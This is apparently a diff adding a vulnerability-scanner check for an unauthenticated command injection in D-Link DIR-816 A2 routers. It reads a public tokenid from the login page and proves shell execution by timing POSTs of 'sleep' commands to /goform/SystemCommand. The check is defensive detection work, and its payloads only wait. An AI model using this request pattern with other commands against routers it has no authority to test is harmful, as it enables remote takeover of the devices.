@@ -1,0 +1,145 @@
+# D-Link DIR-816 A2 <= 1.11 — /goform/SystemCommand command injection (no CVE)
+#
+# On DIR-816 A2 firmware up to 1.11 the form handler /goform/SystemCommand runs the `command` parameter of a POST
+# request in a shell; the only protection is the per-session `tokenid` served in the login page, which anyone can
+# fetch. The reply carries no command output, so execution is proven by timing.
+#
+# Detection (QoD 97, no write):
+#   1. GET /dir_login.asp must carry a tokenid input; its value is read.
+#   2. POST /goform/SystemCommand with command=sleep 0 (baseline), sleep 4 and sleep 7 and the token. A device that
+#      runs the command takes about 4 s and 7 s longer than the baseline, in proportion (the 4 s step adds 3-6 s,
+#      the 7 s step adds 6-9 s), and the baseline itself is fast. A server that answers every request with the same
+#      delay, or ignores the command, shows no such growth and is not reported.
+# `sleep` only waits; nothing is written on the device. Because it executes a command the feed is tagged intrusive
+# (category rce).
+#
+# Ported from OpenVAS/Greenbone NVT 2019/dlink/gb_dlink_dir-816_mult_vuln_jul19.nasl. Differences: sleep 0/4/7 with
+# the response time measured by the engine instead of three whole-second timings.
+uid: c1a79e53-2b8d-4f60-8e15-d3b4f7a60c92
+name: "D-Link DIR-816 A2 SystemCommand command injection"
+description: |
+  /goform/SystemCommand of D-Link DIR-816 A2 routers (firmware up to 1.11) passes the command parameter to a shell.
+  The only check is the tokenid served in the public login page, so any client can run operating system commands.
+
+  The check reads the tokenid from /dir_login.asp, then posts command=sleep 0, sleep 4 and sleep 7 to
+  /goform/SystemCommand and measures the reply times. The finding fires only when the 4 s and 7 s requests take
+  about 4 and 7 seconds longer than the baseline, which proves the commands ran; a server that ignores the command
+  or delays every request alike is not reported. The commands only wait and write nothing.
+cves: []
+severity: critical
+category: rce
+confidence_base: 0.30
+tags: [dlink, dir-816, router, rce, command-injection, time-based, intrusive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.exploit-db.com/exploits/47021"
+  # OpenVAS/Greenbone NASL 2019/dlink/gb_dlink_dir-816_mult_vuln_jul19.nasl
+
+steps:
+  - id: init-login
+    action: set_var
+    var_name: login
+    var_value: {status: 0, body: ""}
+
+  - id: init-t0
+    action: set_var
+    var_name: t0
+    var_value: {status: 0, duration_ms: 0}
+
+  - id: init-t1
+    action: set_var
+    var_name: t1
+    var_value: {status: 0, duration_ms: 0}
+
+  - id: init-t2
+    action: set_var
+    var_name: t2
+    var_value: {status: 0, duration_ms: 0}
+
+  - id: login
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "/dir_login.asp"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: login
+
+  - id: token
+    action: script
+    code: |
+      let b = if type_of(login.body) == "string" { login.body } else { "" };
+      let m = eregmatch("name=[\"']tokenid[\"'] *value=[\"']([0-9a-z]+)[\"']", b);
+      let t = "";
+      if login.status == 200 && type_of(m) == "array" && m.len() > 1 { t = m[1]; }
+      #{ tok: t, ok: t != "" }
+    store_as: tk
+
+  - id: cmd0
+    action: http_request
+    method: POST
+    port: "{{port}}"
+    path: "/goform/SystemCommand"
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "command=sleep 0&tokenid={{tk.tok}}"
+    condition: "tk.ok"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 20
+    store_as: t0
+
+  - id: cmd1
+    action: http_request
+    method: POST
+    port: "{{port}}"
+    path: "/goform/SystemCommand"
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "command=sleep 4&tokenid={{tk.tok}}"
+    condition: "tk.ok && t0.status > 0 && t0.duration_ms < 2500"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 20
+    store_as: t1
+
+  - id: cmd2
+    action: http_request
+    method: POST
+    port: "{{port}}"
+    path: "/goform/SystemCommand"
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "command=sleep 7&tokenid={{tk.tok}}"
+    condition: "tk.ok && t0.status > 0 && t0.duration_ms < 2500 && t1.status > 0 && t1.duration_ms - t0.duration_ms >= 3000"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 20
+    store_as: t2
+
+  - id: check
+    action: script
+    code: |
+      let d1 = t1.duration_ms - t0.duration_ms;
+      let d2 = t2.duration_ms - t0.duration_ms;
+      #{ ok: tk.ok && t0.status > 0 && t1.status > 0 && t2.status > 0 && t0.duration_ms < 2500
+            && d1 >= 3000 && d1 <= 6000 && d2 >= 6000 && d2 <= 9000 }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "D-Link DIR-816 A2 SystemCommand command injection"
+        description: "POSTs of command=sleep 4 and sleep 7 to /goform/SystemCommand delayed the reply by about 4 and 7 seconds compared with sleep 0, which proves the command parameter is run by a shell on the router without authentication."
+        remediation: "Replace or update the DIR-816 A2 (firmware above 1.11 or end-of-life replacement) and keep the router's web interface off untrusted networks."
+        confidence_delta: 0.65
+        qod: 97
+        evidence: "POST /goform/SystemCommand command=sleep 0 / 4 / 7 answered after {{t0.duration_ms}} / {{t1.duration_ms}} / {{t2.duration_ms}} ms"
+      stop: true
